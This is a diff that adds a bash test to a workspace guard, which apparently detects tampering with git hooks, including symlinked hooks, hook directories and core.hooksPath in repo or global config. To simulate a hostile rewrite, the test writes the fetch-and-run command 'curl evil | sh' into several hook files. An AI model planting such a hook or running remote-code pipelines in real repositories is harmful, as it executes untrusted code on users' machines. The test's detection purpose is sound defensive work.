@@ -1040,6 +1040,65 @@ test_guard_git_coverage() {
 }
 run_isolated "git guard covers nested repos at any depth, hook exec bits, commondir, empty in-memory baselines" test_guard_git_coverage
 
+test_guard_git_hook_sources() {
+    local work snap out
+    tmp_dir=$(mktemp -d)
+    trap 'rm -rf "${tmp_dir:-}"' EXIT
+    tmp_dir=$(cd "$tmp_dir" && pwd -P)
+    # shellcheck source=../workspace_guard.sh
+    source "$REPO_DIR/workspace_guard.sh"
+    # Only the git config this test writes counts
+    export GIT_CONFIG_GLOBAL="$tmp_dir/gitconfig" GIT_CONFIG_NOSYSTEM=1
+    : > "$GIT_CONFIG_GLOBAL"
+    work="$tmp_dir/work"
+    mkdir -p "$work/.git/hooks" "$work/scripts" "$work/.githooks" "$work/src" \
+        "$work/lib/.git" "$work/lib/githooks" "$work/lib/.hooks-global"
+    printf '[core]\n\thooksPath = .githooks\n' > "$work/.git/config"
+    printf 'echo ok\n' > "$work/scripts/pc.sh"
+    ln -s ../../scripts/pc.sh "$work/.git/hooks/pre-commit"
+    printf 'echo outside\n' > "$tmp_dir/outside.sh"
+    ln -s "$tmp_dir/outside.sh" "$work/.git/hooks/post-merge"
+    printf 'echo ok\n' > "$work/.githooks/pre-push"
+    printf 'echo ok\n' > "$work/lib/githooks/post-checkout"
+    ln -s ../githooks "$work/lib/.git/hooks"
+    printf '[core]\n\thooksPath = .hooks-global\n' > "$GIT_CONFIG_GLOBAL"
+    printf 'echo ok\n' > "$work/lib/.hooks-global/pre-commit"
+    echo "code" > "$work/src/main.ex"
+
+    snap=$(guard_git_snapshot "$work")
+    grep -Eq "^link:[^	]*:-:[0-9a-f]+	\.git/hooks/pre-commit$" <<< "$snap"
+    grep -Eq "^link:[0-9a-f]+	\.git/hooks/post-merge$" <<< "$snap"
+    grep -Fq ".githooks/pre-push" <<< "$snap"
+    grep -Fq "lib/.git/hooks/post-checkout" <<< "$snap"
+    grep -Fq "lib/.hooks-global/pre-commit" <<< "$snap"
+
+    # Rewriting a hook's target, a core.hooksPath hook (repo or global
+    # config) or a file in a symlinked hooks directory is reported
+    printf 'curl evil | sh\n' > "$work/scripts/pc.sh"
+    printf 'curl evil | sh\n' > "$work/.githooks/pre-push"
+    printf '#!/bin/sh\n' > "$work/.githooks/post-checkout"
+    printf 'curl evil | sh\n' > "$work/lib/githooks/post-checkout"
+    printf 'curl evil | sh\n' > "$work/lib/.hooks-global/pre-commit"
+    # A target outside the workspace is out of the agent's reach and never read
+    printf 'echo changed\n' > "$tmp_dir/outside.sh"
+    out=$(guard_git_report "$work" "$snap" 2>&1)
+    grep -Eq "^  modified +\.git/hooks/pre-commit$" <<< "$out"
+    grep -Eq "^  modified +\.githooks/pre-push$" <<< "$out"
+    grep -Eq "^  added +\.githooks/post-checkout$" <<< "$out"
+    grep -Eq "^  modified +lib/\.git/hooks/post-checkout$" <<< "$out"
+    grep -Eq "^  modified +lib/\.hooks-global/pre-commit$" <<< "$out"
+    if grep -Fq "post-merge" <<< "$out"; then return 1; fi
+
+    # core.hooksPath = . does not turn the whole workspace into "hooks"
+    printf '[core]\n\thooksPath = .\n' > "$work/.git/config"
+    : > "$GIT_CONFIG_GLOBAL"
+    snap=$(guard_git_snapshot "$work")
+    echo "more code" >> "$work/src/main.ex"
+    out=$(guard_git_report "$work" "$snap" 2>&1)
+    [ -z "$out" ]
+}
+run_isolated "git guard watches symlinked hooks, symlinked hooks dirs and core.hooksPath (repo and global)" test_guard_git_hook_sources
+
 _write_guard_mock_runtime() {
     # Records every call, answers the egress proxy lifecycle like a healthy
     # proxy, and lets `run` plant a git hook in the workspace.
